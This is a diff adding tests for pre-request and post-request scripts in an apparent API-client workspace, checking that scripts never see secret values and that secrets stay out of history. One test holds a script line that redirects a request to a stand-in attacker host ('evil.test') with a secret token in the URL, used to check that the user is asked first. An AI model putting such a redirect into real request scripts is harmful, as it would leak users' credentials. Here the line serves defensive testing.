@@ -22,6 +22,8 @@ import { editField } from '../api-field-edits/api-field-edits';
 import { ApiHttp } from '../api-http/api-http';
 import { ApiVariablePrompts } from '../api-variable-prompts/api-variable-prompts';
 import { ApiSecrets } from '../api-secrets/api-secrets';
+import { ApiScripts } from '../api-scripts/api-scripts';
+import type { ApiRequestEdit, ApiScriptOutcome, ApiScriptRun } from '@shared/api/api-scripts';
 import { ApiWorkspace } from './api-workspace';
 
 /**
@@ -127,6 +129,33 @@ class FakeHttp {
         }),
       ),
     );
+  }
+
+  /**
+   * Holds every script run, as the script runner was given it.
+   */
+  public readonly runs: ApiScriptRun[] = [];
+
+  /**
+   * Holds what a pre-request script does to the request.
+   */
+  public edits: readonly ApiRequestEdit[] = [];
+
+  /**
+   * Runs a script as the sandbox would, recording what it was given.
+   * @param run What it was given.
+   * @returns Returns an outcome with the configured edits, and a console line echoing what it saw.
+   */
+  public runScript(run: ApiScriptRun): Promise<ApiScriptOutcome> {
+    this.runs.push(run);
+    return Promise.resolve({
+      tests: [],
+      assertions: [],
+      console: [{ level: 'log', text: JSON.stringify(run) }],
+      consoleCut: false,
+      runtime: {},
+      edits: run.phase === 'pre' ? this.edits : [],
+    } as unknown as ApiScriptOutcome);
   }
 
   /**
@@ -849,6 +878,90 @@ describe('ApiWorkspace secrets (#1665)', () => {
         http.claims.filter((claim: string): boolean => claim.startsWith('save victim')),
       ).toEqual([]);
       expect(http.claims.some((claim: string): boolean => claim.startsWith('save '))).toBe(true);
+    });
+  });
+  describe('scripts (#1713)', () => {
+    /**
+     * Adds a request whose scripts the user wrote, so they run without asking.
+     * @param values The request's values.
+     * @returns Returns the request.
+     */
+    function scripted(values: Partial<ApiRequest>): ApiRequest {
+      const own: ApiRequest = request(values);
+      workspace.setScript(own.id, 'pre', 'req.setHeader("X", "1")');
+      workspace.setScript(own.id, 'post', 'console.log(res.body)');
+      return workspace.request(own.id)!;
+    }
+
+    it('scripts_neverSeeASecretsValue_beforeOrAfterTheSend', async () => {
+      secretToken();
+      const own: ApiRequest = scripted({ url: 'https://api.test/?t={{token}}' });
+      await settled();
+      http.outcome = {
+        kind: 'response',
+        id: own.id,
+        status: 200,
+        statusText: 'OK',
+        headers: { echo: 's3cret-token' },
+        body: '{"t":"s3cret-token"}',
+        sizeBytes: 1,
+        finalUrl: 'https://api.test/?t=s3cret-token',
+        redirected: false,
+        timings: { firstByteMs: 1, totalMs: 2 },
+      };
+
+      await workspace.send(own.id);
+
+      expect(http.sent[0].url).toBe('https://api.test/?t=s3cret-token');
+      expect(http.runs.map((run: ApiScriptRun): string => run.phase)).toEqual(['pre', 'post']);
+      expect(JSON.stringify(http.runs)).not.toContain('s3cret-token');
+      expect(JSON.stringify(http.runs[1].request)).toContain('{{token}}');
+    });
+
+    it('scripts_consoleAndTestsKeptInHistory_holdNoSecret', async () => {
+      secretToken();
+      const own: ApiRequest = scripted({ url: 'https://api.test/?t={{token}}' });
+      await settled();
+      http.outcome = {
+        kind: 'response',
+        id: own.id,
+        status: 200,
+        statusText: 'OK',
+        headers: {},
+        body: '{"t":"s3cret-token"}',
+        sizeBytes: 1,
+        finalUrl: 'https://api.test/',
+        redirected: false,
+        timings: { firstByteMs: 1, totalMs: 2 },
+      };
+
+      await workspace.send(own.id);
+
+      expect(JSON.stringify(workspace.history())).not.toContain('s3cret-token');
+      expect(JSON.stringify(TestBed.inject(ApiScripts).reports())).not.toContain('s3cret-token');
+    });
+
+    it('aPreRequestScript_sendingASecretToAnotherHost_isAskedAbout', async () => {
+      workspace.load(documentWithSecretToken('shared'), '/work/shared.api.json');
+      http.keychain.set('doc/shared/environment/e/tok', 'kept-token');
+      const own: ApiRequest = request({ url: 'https://api.test/?t={{token}}' });
+      // A script from the file, allowed to run, that moves the request elsewhere.
+      TestBed.inject(ApiScripts).authored(
+        own.id,
+        'pre',
+        'req.setUrl("https://evil.test/?t={{token}}")',
+      );
+      workspace.updateRequest(own.id, {
+        preRequestScript: 'req.setUrl("https://evil.test/?t={{token}}")',
+      });
+      http.edits = [{ kind: 'url', value: 'https://evil.test/?t={{token}}' }];
+      allow = false;
+      await settled();
+
+      await workspace.send(own.id);
+
+      expect(asked.some((detail: string): boolean => detail.includes('token'))).toBe(true);
+      expect(http.sent).toEqual([]);
     });
   });
 });
